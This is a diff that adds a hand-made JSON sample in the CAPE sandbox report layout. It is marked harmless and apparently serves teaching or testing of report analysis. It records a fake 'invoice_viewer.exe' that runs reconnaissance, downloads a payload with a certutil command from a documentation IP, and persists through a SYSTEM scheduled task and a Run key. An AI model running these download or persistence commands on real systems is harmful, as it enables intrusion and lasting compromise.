@@ -1,0 +1,34 @@
+﻿{
+  "_note": "Hand-written harmless example in the CAPE report layout. No real sample was run. IPs and domains are documentation values.",
+  "target": {"file": {"name": "invoice_viewer.exe", "sha256": "0000000000000000000000000000000000000000000000000000000000000000"}},
+  "behavior": {
+    "processes": [
+      {"process_id": 4100, "parent_id": 900, "process_name": "invoice_viewer.exe",
+       "module_path": "C:\\Users\\student\\Downloads\\invoice_viewer.exe",
+       "environ": {"CommandLine": "\"C:\\Users\\student\\Downloads\\invoice_viewer.exe\""},
+       "calls": [{"api": "LdrLoadDll"}, {"api": "LdrGetProcedureAddress"}, {"api": "LdrGetProcedureAddress"},
+                 {"api": "IsDebuggerPresent"}, {"api": "GetSystemInfo"}, {"api": "CreateToolhelp32Snapshot"},
+                 {"api": "Process32FirstW"}, {"api": "Process32NextW"}, {"api": "RegOpenKeyExW"},
+                 {"api": "RegSetValueExW"}, {"api": "CreateProcessInternalW"}, {"api": "NtClose"}]},
+      {"process_id": 4120, "parent_id": 4100, "process_name": "cmd.exe",
+       "module_path": "C:\\Windows\\System32\\cmd.exe",
+       "environ": {"CommandLine": "cmd.exe /c whoami /all"},
+       "calls": [{"api": "NtCreateFile"}, {"api": "CreateProcessInternalW"}]},
+      {"process_id": 4130, "parent_id": 4100, "process_name": "certutil.exe",
+       "module_path": "C:\\Windows\\System32\\certutil.exe",
+       "environ": {"CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.23/update.bin C:\\Users\\Public\\update.exe"},
+       "calls": [{"api": "InternetOpenW"}, {"api": "InternetConnectW"}, {"api": "NtWriteFile"}]},
+      {"process_id": 4140, "parent_id": 4100, "process_name": "schtasks.exe",
+       "module_path": "C:\\Windows\\System32\\schtasks.exe",
+       "environ": {"CommandLine": "schtasks.exe /create /tn \"OfficeUpdate\" /tr C:\\Users\\Public\\update.exe /sc onlogon /ru SYSTEM"},
+       "calls": [{"api": "CoCreateInstance"}]}
+    ],
+    "summary": {
+      "write_files": ["C:\\Users\\Public\\update.exe"],
+      "write_keys": ["HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OfficeUpdate"],
+      "mutexes": ["Global\\inv_viewer_mtx_31"]
+    }
+  },
+  "network": {"domains": [{"domain": "files.invoice-viewer.example", "ip": "198.51.100.23"}],
+              "hosts": [{"ip": "198.51.100.23"}, {"ip": "192.168.56.1"}]}
+}
